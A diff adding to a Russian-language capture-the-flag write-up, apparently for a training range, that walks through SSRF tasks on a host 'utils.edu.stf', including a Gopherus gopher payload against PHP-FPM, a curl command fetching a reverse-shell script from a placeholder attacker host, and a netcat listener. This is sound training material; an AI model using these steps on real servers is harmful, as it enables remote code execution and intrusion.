@@ -143,4 +143,44 @@
 
 
 <img width="959" height="627" alt="image" src="https://github.com/user-attachments/assets/a681ae31-9752-40fa-b072-4e9f6470001c" />
+
 6. Получаем рута и флаг /home/lpeflag
+
+
+## WEB 3
+
+### web-3-1 Подделка запроса со стороны сервера (SSRF) на узле `utils.edu.stf`
+
+В URL самой программы просто указываем `http://127.0.0.1:9732` и получаем флаг.
+
+---
+
+### web-3-2 Подделка запроса со стороны сервера (SSRF) на узле `utils.edu.stf`
+
+Пофаззив директории, можно найти `/info.php`, а оттуда узнать используемый API — `Server API FPM/FastCGI`.
+
+1. В подсказках сказано про `gopher`-запросы. Поискав, находим инструмент [Gopherus](https://github.com/tarunkant/Gopherus).
+   Проверяем через существующий PHP-файл — в нашем случае мы точно знаем про `utils.edu.stf/convert.php`.
+2. Генерируем пейлоад:
+
+<img width="933" height="494" alt="image" src="https://github.com/user-attachments/assets/17861253-6a98-4284-b6ca-6c059a73d42a" />
+
+3. Проверяем выполнение через `file:///tmp/id.txt`:
+
+<img width="561" height="163" alt="image" src="https://github.com/user-attachments/assets/e7f2d226-6d85-42d3-a3cf-7891a98649c3" />
+
+4. Мы можем записывать и вызывать файлы — прокинем рев-шелл.
+5. Поднимаем сервер на Python и скачиваем шелл через Gopherus:
+   ```bash
+   curl -o /tmp/shell.php http://YOUR_IP:PORT/shell.php
+   ```
+6. На своем ПК запускаем прослушиватель:
+   ```bash
+   nc -lvnp 6767
+   ```
+7. Последним шагом в Gopherus указываем:
+   ```text
+   /var/www/html/convert.php
+   php /tmp/shell.php
+   ```
+8. Получаем шелл и флаг.
